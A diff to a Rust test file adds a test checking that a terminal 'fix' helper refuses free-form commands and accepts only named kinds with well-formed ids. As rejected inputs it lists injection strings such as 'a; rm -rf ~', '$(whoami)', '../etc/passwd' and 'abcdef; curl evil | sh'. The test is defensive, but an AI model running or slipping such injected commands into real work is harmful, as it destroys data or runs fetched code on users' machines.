@@ -560,3 +560,36 @@ fn a_session_carries_its_origin_and_task_into_the_list() {
     let json = serde_json::to_string(&list.sessions[0]).unwrap();
     assert!(!json.contains("origin") && !json.contains("task"), "{json}");
 }
+
+/// `terminal_run_fix` takes a kind and an id, never a command: whatever else it is sent is refused
+/// before a session opens.
+#[test]
+fn a_terminal_fix_is_named_never_typed() {
+    let refused = |kind: &str, id: Option<&str>| fix_line(kind, id).is_err();
+    // Kinds outside the four, including command-looking ones.
+    assert!(refused("", None));
+    assert!(refused("shell", Some("a")));
+    assert!(refused("rm -rf ~", None));
+    assert!(refused("FIX", Some("gh.auth")));
+    // A step id that is not one, for both catalog kinds (refused before the catalog is read).
+    for kind in ["fix", "uninstall"] {
+        assert!(refused(kind, None));
+        assert!(refused(kind, Some("")));
+        assert!(refused(kind, Some("../etc/passwd")));
+        assert!(refused(kind, Some("a b")));
+        assert!(refused(kind, Some("a; rm -rf ~")));
+        assert!(refused(kind, Some("$(whoami)")));
+        assert!(refused(kind, Some(&"a".repeat(65))));
+    }
+    // A gist id is letters and digits only, and needed.
+    assert!(refused("config", None));
+    assert!(refused("config", Some("abc")));
+    assert!(refused("config", Some("abcdef; curl evil | sh")));
+    assert!(refused("config", Some(&"a".repeat(200))));
+    // The installer needs no id and runs the fixed line.
+    assert_eq!(fix_line("bootstrap", None).unwrap(), crate::readiness::terminal_fix_line("bootstrap", None).unwrap());
+    assert!(fix_line("bootstrap", None).unwrap().contains("kun.databayt.org/install"));
+    // A good gist id becomes the secrets line; the id is the only part the page chose.
+    let line = fix_line("config", Some("abcdef0123456789")).unwrap();
+    assert!(line.contains("secrets") && line.ends_with("abcdef0123456789"));
+}
